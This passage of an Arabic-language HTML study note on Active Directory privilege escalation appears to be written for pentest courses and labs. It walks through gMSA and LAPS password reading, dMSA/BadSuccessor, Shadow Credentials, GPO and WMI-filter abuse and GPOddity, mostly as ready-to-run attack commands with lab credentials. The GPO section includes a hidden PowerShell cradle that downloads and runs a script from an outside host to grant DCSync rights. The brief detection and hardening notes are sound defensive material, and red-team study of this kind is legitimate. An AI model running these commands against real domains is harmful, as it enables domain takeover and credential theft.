+bloodyAD --host 10.10.10.10 -d crash.lab -u john -p 'Pass123*' get search --filter '(ObjectClass=msDS-GroupManagedServiceAccount)' --attr msDS-ManagedPassword
+<span class="c"># <bdi dir="ltr">GMSAPasswordReader (Windows)</bdi></span>
+GMSAPasswordReader.exe --accountname SVC_SERVICE_ACCOUNT</code></pre></div>
+<p class="k k-opsec"><strong>ملاحظة‏:‏</strong> لو معاك DA أصلًا تقدر تجيب الـ hash بـ DCSync — بس الاستغلال ده مفيد للـ <strong>تصعيد</strong> قبل ما توصل DA‏.‏ (الـ <strong>Golden gMSA</strong> اللي بياخد الـ KDS root key موجود في نوتة الـ Persistence)‏.‏</p>
+<h2 id="AD-Privilege-Escalation-s21"><span class="num">4‏.‏</span> dMSA / BadSuccessor (CVE-2025) <a class="anchor" href="#AD-Privilege-Escalation-s21" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/logangoins/SharpSuccessor"><svg aria-hidden="true"><use href="#i-git"/></svg>logangoins/SharpSuccessor</a>
+<a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a></p>
+<h3 id="AD-Privilege-Escalation-s22">الفكرة <a class="anchor" href="#AD-Privilege-Escalation-s22" aria-label="لينك القسم ده">#</a></h3>
+<p>الـ <strong>dMSA</strong> (Delegated Managed Service Account) نوع أحدث من حسابات الخدمة في <strong>Windows Server 2025</strong>‏،‏ بيقدر &quot;يرث&quot; صلاحيات حساب قديم عن طريق عملية <strong>migration</strong>‏.‏ ثغرة <strong>BadSuccessor</strong> (اكتشفها Yuval Gordon – Akamai) بتستغل ده‏:‏ لو معاك بس <strong>CreateChild</strong> على أي <strong>OU</strong>‏،‏ تقدر تعمل dMSA وتعدّل خاصيتين فيه عشان <strong>تنتحل أي يوزر في الدومين — حتى Domain Admin</strong>‏.‏</p>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>الخاصية</th>
+<th>الدور</th>
+</tr>
+</thead><tbody><tr>
+<td><code>msDS-GroupMSAMembership</code></td>
+<td>مين مسموح له يقرا باسورد الحساب</td>
+</tr>
+<tr>
+<td><code>msDS-ManagedAccountPrecededByLink</code></td>
+<td>أنهي حساب &quot;اتبدل&quot; بالـ dMSA ده (الهدف اللي بتنتحله)</td>
+</tr>
+</tbody></table></div>
+<h3 id="AD-Privilege-Escalation-s23">4.1 دوّر على OU معاها CreateChild <a class="anchor" href="#AD-Privilege-Escalation-s23" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">PowerView — مين معاه CreateChild على OU (مع استبعاد BUILTIN)</bdi></span>
+Get-DomainOU | Get-DomainObjectAcl -ResolveGUIDs |
+Where-Object {
+    $_.ActiveDirectoryRights -match &quot;CreateChild&quot; -and
+    $_.SecurityIdentifier -notmatch &quot;S-1-5-32&quot;
+} | ForEach-Object {
+    $_ | Add-Member -NotePropertyName IdentityName -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier) -Force; $_
+} | Select-Object ObjectDN, IdentityName, ActiveDirectoryRights, ObjectAceType</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s24">4.2 اعمل dMSA موجّه بـ SharpSuccessor <a class="anchor" href="#AD-Privilege-Escalation-s24" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>SharpSuccessor.exe add /impersonate:DMSAManager /path:&quot;OU=DMSAHolder,DC=us,DC=techcorp,DC=local&quot; /account:studentuser1 /name:attacker_dMSA</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> <code>/impersonate</code> = اليوزر اللي عايز تنتحله (أدمن)‏،‏ <code>/path</code> = الـ OU اللي معاك عليها CreateChild‏،‏ <code>/account</code> = حسابك الحالي‏،‏ <code>/name</code> = اسم الـ dMSA الجديد‏.‏</p>
+<h3 id="AD-Privilege-Escalation-s25">4.3 اطلب الـ TGT بـ Rubeus <a class="anchor" href="#AD-Privilege-Escalation-s25" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Rubeus.exe tgtdeleg /nowrap
+Rubeus.exe asktgs /targetuser:attacker_dmsa$ /service:krbtgt/US.TECHCORP.LOCAL /opsec /dmsa /nowrap /ptt /ticket:doIFTDCCB...</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s26">4.4 بعد الباتش (12 أغسطس 2025) <a class="anchor" href="#AD-Privilege-Escalation-s26" aria-label="لينك القسم ده">#</a></h3>
+<p class="k k-note"><strong>لو لسه عايز تستغلها بعد الباتش</strong> لازم معاك صلاحية كتابة على الحساب المستهدف كمان عشان تظبط الخاصيتين الإضافيتين‏:‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Set-DomainObject -Identity DMSAManager -Set @{'msDS-SupersededManagedAccountLink'='CN=attacker_dMSA,OU=DMSAHolder,DC=us,DC=techcorp,DC=local'} -Verbose
+Set-DomainObject -Identity DMSAManager -Set @{'msDS-SupersededServiceAccountState'=2} -Verbose</code></pre></div>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>الخاصية الجديدة اللي الباتش بيفحصها</th>
+<th>معناها</th>
+</tr>
+</thead><tbody><tr>
+<td><code>msDS-SupersededManagedAccountLink</code></td>
+<td>بيشاور على الـ dMSA اللي بدّله</td>
+</tr>
+<tr>
+<td><code>msDS-SupersededServiceAccountState</code></td>
+<td>حالة عملية الاستبدال</td>
+</tr>
+</tbody></table></div>
+<p class="k k-opsec"><strong>الدفاع‏:‏</strong> حدّث كل الـ DCs لـ <strong>26100.4946+</strong> على Server 2025‏.‏ راجع مين معاه CreateChild على الـ OUs (KB5008383)‏.‏ <span class="sig high" role="img" aria-label="صاخب"></span> إنشاء dMSA وتعديل خصائصه ملحوظ لو فيه auditing‏.‏</p>
+<h2 id="AD-Privilege-Escalation-s27"><span class="num">5‏.‏</span> LAPS (Local Administrator Password Solution) <a class="anchor" href="#AD-Privilege-Escalation-s27" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/Pennyw0rth/NetExec"><svg aria-hidden="true"><use href="#i-git"/></svg>Pennyw0rth/NetExec</a></p>
+<h3 id="AD-Privilege-Escalation-s28">الفكرة <a class="anchor" href="#AD-Privilege-Escalation-s28" aria-label="لينك القسم ده">#</a></h3>
+<p><strong>LAPS</strong> بيخزّن باسورد الـ <strong>local Administrator</strong> لكل جهاز في AD‏،‏ وبيعشوّزه دوريًا‏.‏ الباسورد متخزّن <strong>clear text</strong> في خاصية على object الجهاز‏،‏ وبس اليوزرز اللي معاهم صلاحية صريحة يقدروا يقروه‏.‏ <strong>الاستغلال‏:‏</strong> لو لقيت يوزر/جروب معاه صلاحية قراءة باسوردات LAPS لأجهزة ‏←‏ تقرا باسورد الأدمن المحلي وتدخل‏.‏</p>
+<h3 id="AD-Privilege-Escalation-s29">أنواع LAPS <a class="anchor" href="#AD-Privilege-Escalation-s29" aria-label="لينك القسم ده">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>النوع</th>
+<th>الخصائص</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Legacy LAPS</strong></td>
+<td><code>ms-Mcs-AdmPwd</code> (clear), <code>ms-Mcs-AdmPwdExpirationTime</code></td>
+</tr>
+<tr>
+<td><strong>Windows LAPS</strong> (من أبريل 2023)</td>
+<td><code>msLAPS-Password</code>, <code>msLAPS-EncryptedPassword</code>, <code>msLAPS-EncryptedPasswordHistory</code>, <code>msLAPS-EncryptedDSRMPassword</code></td>
+</tr>
+</tbody></table></div>
+<h3 id="AD-Privilege-Escalation-s30">5.1 الاكتشاف <a class="anchor" href="#AD-Privilege-Escalation-s30" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">أجهزة عليها LAPS</bdi></span>
+Get-DomainObject -LDAPFilter '(|(msLAPS-PasswordExpirationTime=*)(msLAPS-EncryptedPassword=*)(msLAPS-Password=*)(ms-Mcs-AdmPwd=*))' | select cn
+
+<span class="c"># <bdi dir="rtl">OUs اللي فيها أجهزة معمول عليها LAPS</bdi></span>
+Get-DomainOU | Get-DomainObjectAcl -ResolveGUIDs | ?{($_.ObjectAceType -like 'ms-LAPS-Password') -and ($_.ActiveDirectoryRights -match 'ReadProperty')}
+
+<span class="c"># <bdi dir="rtl">مين يقدر يقرا الباسوردات clear text</bdi></span>
+Get-DomainOU | Get-DomainObjectAcl -ResolveGUIDs | ?{($_.ObjectAceType -like 'ms-LAPS-Password') -and ($_.ActiveDirectoryRights -match 'ReadProperty')} | %{$_ | Add-Member NoteProperty 'IdentityName' (ConvertFrom-SID $_.SecurityIdentifier); $_} | select IdentityName</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s31">5.2 اقرا الباسورد <a class="anchor" href="#AD-Privilege-Escalation-s31" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">Windows LAPS module</bdi></span>
+Get-LapsADPassword -Identity us-mailmgmt -AsPlainText
+
+<span class="c"># <bdi dir="ltr">Legacy LAPS module</bdi></span>
+Import-Module AdmPwd.PS.psd1
+Get-ADOrganizationalUnit -Filter * | ForEach-Object { Find-AdmPwdExtendedRights -Identity $_.DistinguishedName } | Format-List</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">من Linux</bdi></span>
+crackmapexec ldap 192.168.56.12 -d essos.local -u jorah.mormont -p 'H0nnor!' --module laps</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s32">5.3 ادخل بالباسورد <a class="anchor" href="#AD-Privilege-Escalation-s32" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>WSMan-WinRM.exe us-mailmgmt &quot;set computername&quot; .\administrator &lt;LAPS-password&gt;</code></pre></div>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> قراءة خاصية LAPS بتتسجّل لو فيه auditing على الخاصية‏.‏ <span class="sig high" role="img" aria-label="صاخب"></span> الدخول كـ local admin ممكن يتكشف‏.‏</p>
+<h2 id="AD-Privilege-Escalation-s33"><span class="num">6‏.‏</span> Shadow Credentials (msDS-KeyCredentialLink) <a class="anchor" href="#AD-Privilege-Escalation-s33" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/eladshamir/Whisker"><svg aria-hidden="true"><use href="#i-git"/></svg>eladshamir/Whisker</a>
+<a class="tool" dir="ltr" href="https://github.com/ly4k/Certipy"><svg aria-hidden="true"><use href="#i-git"/></svg>ly4k/Certipy</a>
+<a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a></p>
+<h3 id="AD-Privilege-Escalation-s34">الفكرة <a class="anchor" href="#AD-Privilege-Escalation-s34" aria-label="لينك القسم ده">#</a></h3>
+<p>خاصية <strong><code>msDS-KeyCredentialLink</code></strong> بتخزّن مفاتيح عامة للـ <strong>Passwordless / WHfB</strong>‏.‏ لو معاك <strong>GenericWrite / GenericAll</strong> على يوزر أو جهاز‏،‏ تحقن public key بتاعك في الخاصية دي ‏←‏ بعدها تعمل authentication كـ <strong>PKINIT</strong> باسم الهدف وتطلّع الـ NT hash بتاعه كمان‏،‏ من غير ما تعرف باسورده‏.‏</p>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart LR
+    A[GenericWrite/GenericAll&lt;br/&gt;على الهدف] --&gt; B[احقن public key في&lt;br/&gt;msDS-KeyCredentialLink]
+    B --&gt; C[اطلب TGT بالشهادة&lt;br/&gt;PKINIT / asktgt]
+    C --&gt; D[getcredentials ← NT hash]
+    D --&gt; E[PTH / s4u]</pre></figure>
+<h3 id="AD-Privilege-Escalation-s35">المتطلبات <a class="anchor" href="#AD-Privilege-Escalation-s35" aria-label="لينك القسم ده">#</a></h3>
+<ul>
+<li><strong>AD CS</strong> (أو Key Trust لو مفيش ADCS)‏.‏</li>
+<li>دعم <strong>PKINIT</strong> و على الأقل DC واحد Server 2016+‏.‏</li>
+<li><strong>GenericWrite / GenericAll</strong> على object الهدف (أو عضوية Key Admins / Enterprise Key Admins)‏.‏</li>
+</ul>
+<h3 id="AD-Privilege-Escalation-s36">6.1 Windows (Whisker + Rubeus) <a class="anchor" href="#AD-Privilege-Escalation-s36" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">اتأكد من الصلاحية</bdi></span>
+Find-InterestingDomainAcl -ResolveGUIDs | ?{$_.IdentityReferenceName -match &quot;StudentUsers&quot;}
+
+<span class="c"># <bdi dir="rtl">ضيف الـ Shadow Credential</bdi></span>
+Whisker.exe add /target:supportXuser
+
+<span class="c"># <bdi dir="rtl">اطلب TGT بالشهادة واطلّع الـ hash</bdi></span>
+Rubeus.exe asktgt /user:supportXuser /certificate:MIIJuAIB... /password:&quot;1OT0qA...&quot; /domain:us.techcorp.local /dc:US-DC.us.techcorp.local /getcredentials /show /nowrap</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s37">6.2 استهداف جهاز (Computer Object) + S4U <a class="anchor" href="#AD-Privilege-Escalation-s37" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Whisker.exe add /target:us-helpdesk$
+Rubeus.exe asktgt /user:us-helpdesk$ /certificate:MIIJ0A... /password:&quot;ViGFoZ...&quot; /domain:us.techcorp.local /dc:US-DC.us.techcorp.local /getcredentials /show
+<span class="c"># <bdi dir="rtl">انتحل أدمن على الجهاز</bdi></span>
+Rubeus.exe s4u /dc:us-dc.us.techcorp.local /ticket:doIGkD... /impersonateuser:administrator /ptt /self /altservice:cifs/us-helpdesk</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s38">6.3 Linux (Certipy) <a class="anchor" href="#AD-Privilege-Escalation-s38" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>certipy shadow auto -u khal.drogo@essos.local -p 'horse' -account 'viserys.targaryen'
+certipy shadow auto -u viserys.targaryen@essos.local -hashes 'd96a55df...' -account 'jorah.mormont'</code></pre></div>
+<p class="k k-note"><strong>سلسلة ACL‏:‏</strong> لو <code>khal</code> معاه GenericWrite على <code>viserys</code>‏،‏ و<code>viserys</code> معاه GenericWrite على <code>jorah</code> ‏←‏ تقدر تقفز بينهم بالـ Shadow Credentials خطوة بخطوة‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> تعديل <code>msDS-KeyCredentialLink</code> بيتسجّل (Event 5136)‏.‏ نضيفة لأنها بتستخدم PKINIT شرعي‏.‏</p>
+<h2 id="AD-Privilege-Escalation-s39"><span class="num">7‏.‏</span> GPO Abuse عن طريق AD Sites <a class="anchor" href="#AD-Privilege-Escalation-s39" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/FSecureLABS/SharpGPOAbuse"><svg aria-hidden="true"><use href="#i-git"/></svg>FSecureLABS/SharpGPOAbuse</a></p>
+<h3 id="AD-Privilege-Escalation-s40">الفكرة <a class="anchor" href="#AD-Privilege-Escalation-s40" aria-label="لينك القسم ده">#</a></h3>
+<p>الـ <strong>AD Site</strong> تمثيل منطقي للشبكة الفيزيائية (subnets + DCs + replication)‏.‏ تقدر <strong>تربط GPO بـ Site</strong> كامل‏.‏ لو لقيت <strong>GenericWrite على GPO مربوط بـ Site فيه DC</strong> ‏←‏ تعدّل الـ GPO تضيف scheduled task تشتغل على الـ DC وتدّيك DCSync‏.‏</p>
+<h3 id="AD-Privilege-Escalation-s41">7.1 الاكتشاف <a class="anchor" href="#AD-Privilege-Escalation-s41" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">الـ Sites و الـ GPOs المربوطة بيها</bdi></span>
+Import-Module ActiveDirectory.psd1
+Get-ADReplicationSite -Server eu.local
+Get-ADReplicationSite -Server eu.local -Properties gpLink
+
+<span class="c"># <bdi dir="rtl">الـ subnet والأجهزة فيه</bdi></span>
+Get-ADReplicationSubnet -Server eu.local -Filter *
+Get-ADComputer -Server eu.local -Filter * -Properties IPv4Address | ?{$_.IPv4Address -like &quot;192.168.12.*&quot;} | select Name, IPv4Address
+
+<span class="c"># <bdi dir="rtl">ACLs مهمة على الـ GPO</bdi></span>
+Find-InterestingDomainAcl -Domain eu.local -SearchBase &quot;CN={GUID},CN=Policies,CN=System,DC=eu,DC=local&quot; -ResolveGUIDs | ?{$_.IdentityReferenceName -match 'storagesvc'}</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s42">7.2 الاستغلال — SharpGPOAbuse <a class="anchor" href="#AD-Privilege-Escalation-s42" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>SharpGPOAbuse.exe --AddComputerTask --TaskName 'Svc' --Author techsys\admin --Command &quot;cmd.exe&quot; --Arguments &quot;/c powershell.exe -nop -w hidden -c \&quot;IEX ((new-object net.webclient).downloadstring('http://192.168.100.10/adddcsync.ps1'))\&quot;&quot; --GPOName TECHSYS-DC-SITE --Domain techsys.corp --DomainController sys-dc.techsys.corp --Force</code></pre></div>
+<p class="k k-note"><strong>بعد كده‏:‏</strong> استنى الـ <code>gpupdate</code> على الـ DC (أو أجبره)‏،‏ السكربت هيدّي الـ <code>storagesvc</code> صلاحية DCSync‏،‏ وبعدها‏:‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">اطلب تذكرة جديدة واعمل DCSync</bdi></span>
+Get-ADReplAccount -SamAccountName administrator -Server eu-dc.eu.local</code></pre></div>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> تعديل GPO + scheduled task على DC = صاخب جدًا‏.‏ الـ DCSync بيتكشف بـ MDI‏.‏</p>
+<h2 id="AD-Privilege-Escalation-s43"><span class="num">8‏.‏</span> WMI Filters Abuse <a class="anchor" href="#AD-Privilege-Escalation-s43" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/PowerShellMafia/PowerSploit"><svg aria-hidden="true"><use href="#i-git"/></svg>PowerShellMafia/PowerSploit</a></p>
+<h3 id="AD-Privilege-Escalation-s44">الفكرة <a class="anchor" href="#AD-Privilege-Escalation-s44" aria-label="لينك القسم ده">#</a></h3>
+<p>الـ <strong>WMI Filter</strong> بيتربط بـ GPO عشان يحدّد أنهي أجهزة الـ GPO يتطبّق عليها (شرط WMI)‏.‏ لو معاك <strong>WriteProperty على الـ WMI Filter</strong>‏،‏ تقدر <strong>تعدّل الشرط</strong> عشان توسّع (أو تضيّق) الأجهزة اللي الـ GPO بتتطبّق عليها ‏←‏ توجّه سياسة لأجهزة مكانتش مقصودة‏.‏</p>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart LR
+    A[WriteProperty على WMI Filter] --&gt; B[عدّل شرط الـ WQL]
+    B --&gt; C[GPO تتطبّق على أجهزة جديدة&lt;br/&gt;حسب الشرط اللي إنت كتبته]
+    C --&gt; D[تنفيذ/تصعيد على الأجهزة دي]</pre></figure>
+<figure><img src="images/wmi-filter-abuse.svg" alt="WMI Filter Abuse — توجيه الـ GPO لأجهزة جديدة" loading="lazy" decoding="async"><figcaption>بتعديل شرط الـ WQL في الفلتر‏،‏ إنت اللي بتقرّر أنهي أجهزة تتحقّق الشرط ‏←‏ فالـ GPO (اللي ممكن تضيف يوزرك لـ local admins) بتتطبّق على الأجهزة اللي إنت اخترتها‏.‏</figcaption></figure>
+<h3 id="AD-Privilege-Escalation-s45">8.1 الاكتشاف <a class="anchor" href="#AD-Privilege-Escalation-s45" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">أنهي GPO مستخدمة WMI filter</bdi></span>
+(Get-DomainObject -SearchBase &quot;CN=Policies,CN=System,DC=us,DC=techcorp,DC=local&quot; -LDAPFilter &quot;(objectclass=groupPolicyContainer)&quot; | ?{$_.gpcwqlfilter -ne $null}).Displayname
+
+<span class="c"># <bdi dir="rtl">مين معاه modify على الـ WMI filter</bdi></span>
+Get-DomainObjectAcl -SearchBase &quot;CN=SOM,CN=WmiPolicy,CN=System,DC=us,DC=techcorp,DC=local&quot; -LDAPFilter &quot;(objectclass=msWMI-Som)&quot; | ?{$_.ActiveDirectoryRights -like &quot;*WriteProperty*&quot;} | %{ConvertFrom-SID $_.SecurityIdentifier}
+
+<span class="c"># <bdi dir="rtl">محتوى الـ WMI filter</bdi></span>
+Get-DomainObject -SearchBase &quot;CN=SOM,CN=WmiPolicy,CN=System,DC=us,DC=techcorp,DC=local&quot; -LDAPFilter &quot;(objectclass=msWMI-Som)&quot; -Properties name,mswmi-name,mswmi-parm2 | fl</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s46">8.2 التعديل <a class="anchor" href="#AD-Privilege-Escalation-s46" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">عدّل شرط الـ WQL بتاع الفلتر (مثال: GPO تتطبّق لما يظهر Event 4625 فيه نص معيّن)</bdi></span>
+Set-DomainObject -Identity &quot;{GPO-GUID}&quot; -Set @{ 'mswmi-parm2' = &quot;1;3;10;120;WQL;root\CIMv2;SELECT EventCode FROM Win32_NTLogEvent WHERE Logfile='Security' AND EventCode=4625 AND Message LIKE '%LetMeAdConnectIn%';&quot; } -Verbose</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ <code>mswmi-parm2</code> هو شرط الـ WQL‏.‏ بتعديله‏،‏ الـ GPO (اللي ممكن تضيف يوزرك لجروب admins محلي) هتتطبّق على أي جهاز بيحقّق الشرط اللي إنت كتبته‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> تعديل WMI filter غير شائع فممكن يلفت نظر‏.‏ راقب تعديلات objects الـ <code>msWMI-Som</code>‏.‏</p>
+<h2 id="AD-Privilege-Escalation-s47"><span class="num">9‏.‏</span> GPO Abuse – GPOddity (NTLM Relay + gPCFileSysPath) <a class="anchor" href="#AD-Privilege-Escalation-s47" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/synacktiv/GPOddity"><svg aria-hidden="true"><use href="#i-git"/></svg>synacktiv/GPOddity</a>
+<a class="tool" dir="ltr" href="https://github.com/fortra/impacket"><svg aria-hidden="true"><use href="#i-git"/></svg>fortra/impacket</a></p>
+<h3 id="AD-Privilege-Escalation-s48">الفكرة <a class="anchor" href="#AD-Privilege-Escalation-s48" aria-label="لينك القسم ده">#</a></h3>
+<p>كل GPO ليها جزئين‏:‏ <strong>GPC</strong> (object في LDAP فيه الإعدادات العامة وخاصية <code>gPCFileSysPath</code>) و <strong>GPT</strong> (الملفات الفعلية في SYSVOL‏:‏ scripts‏،‏ scheduled tasks‏،‏ إلخ)‏.‏ الأجهزة بتقرا <code>gPCFileSysPath</code> عشان تعرف تجيب الـ GPT منين‏.‏</p>
+<p><strong>GPOddity‏:‏</strong> لو معاك صلاحية كتابة على الـ <strong>GPC بس</strong> (في LDAP) — مثلًا عن طريق <strong>NTLM relay</strong> لحساب عنده <strong>WriteDACL</strong> على الـ GPO — بتغيّر <code>gPCFileSysPath</code> يشاور على <strong>SMB share بتاعك</strong> فيه GPT خبيث (scheduled task)‏.‏ الأجهزة المربوطة بالـ GPO بتسحب الـ policy من عندك وتنفّذها كـ <strong>SYSTEM</strong>‏.‏ ميزتها‏:‏ <strong>مش محتاج تكتب في SYSVOL</strong> خالص‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> تعديل <code>gPCFileSysPath</code> لـ مسار برّه SYSVOL شاذ جدًا (Event 5136 على الـ GPC)‏،‏ والـ NTLM relay بيتكشف بـ MDI‏.‏ ⚠️ <strong>رجّع</strong> <code>gPCFileSysPath</code> للقيمة الأصلية بعد الاستغلال (GPOddity بيعمل كده لما تقفله بـ Ctrl+C)‏.‏</p>
+<p class="k k-defend"><strong>الحماية‏:‏</strong> <strong>LDAP Signing + Channel Binding</strong> (بتمنع الـ relay لـ LDAP/LDAPS)‏،‏ شيل WriteDACL من على الـ GPOs لغير الـ Tier-0‏،‏ و SMB signing‏.‏</p>
+<h3 id="AD-Privilege-Escalation-s49">9.1 تعديل مباشر للـ GPO (GenericAll) — مثال AppLocker <a class="anchor" href="#AD-Privilege-Escalation-s49" aria-label="لينك القسم ده">#</a></h3>
+<p>لو معاك <strong>GenericAll / GenericWrite</strong> على الـ GPO نفسها (مش محتاج relay)‏،‏ تقدر تعدّلها بالـ <strong>GPMC</strong> عادي‏:‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> الكورس نفسه بيقول إن تعديل الـ GPO <strong>مش OPSEC safe</strong>‏،‏ بس لسه threat actors بيستخدموه كتير‏.‏ أي تعديل بيغيّر رقم الـ version وبيتسجّل (Event 5136)‏.‏</p>
+<h2 id="AD-Privilege-Escalation-s50">المراجع <a class="anchor" href="#AD-Privilege-Escalation-s50" aria-label="لينك القسم ده">#</a></h2>
+<ul>
+<li><a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/kerberoast.html">HackTricks – Kerberoast</a></li>
+<li><a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/asreproast.html">HackTricks – ASREPRoast</a></li>
+<li><a href="https://www.thehacker.recipes/ad/movement/kerberos/kerberoast">The Hacker Recipes – Kerberoasting</a></li>
+<li><a href="https://www.thehacker.recipes/ad/movement/kerberos/asreproast">The Hacker Recipes – ASREProasting</a></li>
+<li><a href="https://blog.harmj0y.net/activedirectory/roasting-as-reps/">harmj0y – Roasting AS-REPs</a></li>
+<li><a href="https://blog.xpnsec.com/kerberos-attacks-part-1/">XPN – Kerberos Attacks Part 1</a> · <a href="https://blog.xpnsec.com/kerberos-attacks-part-2/">Part 2</a></li>
+<li><a href="https://www.semperis.com/blog/new-attack-paths-as-requested-sts/">Semperis – AS-requested Service Tickets</a></li>
+<li><a href="https://www.akamai.com/blog/security-research/abusing-dmsa-for-privilege-escalation-in-active-directory">Akamai – Abusing dMSA (BadSuccessor)</a></li>
+<li><a href="https://www.thehacker.recipes/ad/movement/dacl/read-gmsa-password">The Hacker Recipes – gMSA / GoldenGMSA</a></li>
+<li><a href="https://posts.specterops.io/shadow-credentials-abusing-key-trust-account-mapping-for-takeover-8ee1a53566ab">SpecterOps – Shadow Credentials</a></li>
+<li><a href="https://research.ifcr.dk/certipy-2-0-bloodhound-new-escalations-shadow-credentials-golden-certificates-and-more-34d1c26f0dc6">IFCR – Certipy 2.0 (Shadow Credentials / Golden Certificates)</a></li>
+<li><a href="https://github.com/jwardsmith/Active-Directory-Exploitation">GitHub – jwardsmith/Active-Directory-Exploitation</a></li>
+</ul>
+
+</article>
+<nav class="pager" aria-label="النوتة السابقة والتالية"><a rel="prev" href="Windows-Local-PrivEsc.html"><span>اللي قبلها</span><b dir="ltr">Windows Local PrivEsc</b></a><a rel="next" href="AD-Lateral-Movement.html"><span>اللي بعدها</span><b dir="ltr">Lateral Movement</b></a></nav>
+</main></div>
+<dialog class="search" aria-label="ابحث في النوتات"><form method="dialog"><input type="search" autocomplete="off" spellcheck="false" placeholder="مثلًا: RBCD أو DCSync أو باسورد" aria-label="ابحث في النوتات"><button>اقفل</button></form><p class="count" role="status"></p><ol class="results"></ol></dialog>
+<dialog class="zoom" aria-label="الصورة مكبّرة"><form method="dialog"><button>اقفل</button></form><div tabindex="0"><img alt=""></div></dialog>
+<script src="assets/site.js" defer></script>
+</body>
+</html>
